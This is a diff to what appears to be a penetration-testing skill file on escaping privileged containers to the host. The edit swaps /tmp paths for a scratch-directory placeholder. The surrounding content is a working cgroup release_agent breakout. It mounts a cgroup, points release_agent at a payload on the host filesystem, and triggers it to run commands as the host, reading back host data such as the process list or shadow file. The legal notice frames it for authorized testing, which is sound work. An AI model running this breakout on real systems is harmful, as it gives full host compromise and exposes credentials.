@@ -27,6 +27,9 @@ nist_csf:
 mitre_attack:
 - T1611
 ---
+
+> Scratch paths in examples: before executing or saving a configuration, replace `<scratch-dir>` with an existing, authorized absolute temporary directory resolved by the running environment. In shell use its configured `TMPDIR`; in Python use `tempfile.gettempdir()`. For an external application, resolve one path visible to both processes. The placeholder is not a literal directory.
+
 # Escaping Containers to Host
 
 > **Legal Notice:** This skill is for authorized security testing and educational purposes only. Container breakout grants full host compromise. Only run these techniques against systems you own or have explicit written authorization to test. Unauthorized use is illegal and may violate computer fraud laws.
@@ -120,14 +123,14 @@ A `--privileged` container (or one with `CAP_SYS_ADMIN`) can mount a cgroup hier
 ```bash
 # Confirm we can mount (CAP_SYS_ADMIN present)
 # Create a cgroup mount and enable release_agent notification
-mkdir /tmp/cgrp && mount -t cgroup -o rdma cgroup /tmp/cgrp 2>/dev/null || \
-  mount -t cgroup -o memory cgroup /tmp/cgrp
-mkdir /tmp/cgrp/x
-echo 1 > /tmp/cgrp/x/notify_on_release
+mkdir <scratch-dir>/cgrp && mount -t cgroup -o rdma cgroup <scratch-dir>/cgrp 2>/dev/null || \
+  mount -t cgroup -o memory cgroup <scratch-dir>/cgrp
+mkdir <scratch-dir>/cgrp/x
+echo 1 > <scratch-dir>/cgrp/x/notify_on_release
 
 # Find the container rootfs path on the host
 host_path=$(sed -n 's/.*\perdir=\([^,]*\).*/\1/p' /etc/mtab | head -1)
-echo "$host_path/cmd" > /tmp/cgrp/release_agent
+echo "$host_path/cmd" > <scratch-dir>/cgrp/release_agent
 
 # Payload that runs on the HOST
 cat > /cmd <<'EOF'
@@ -139,7 +142,7 @@ EOF
 chmod +x /cmd
 
 # Trigger: spawn and immediately exit a process in the cgroup
-sh -c "echo \$\$ > /tmp/cgrp/x/cgroup.procs"
+sh -c "echo \$\$ > <scratch-dir>/cgrp/x/cgroup.procs"
 cat /output   # host process list / shadow proves escape
 ```
 
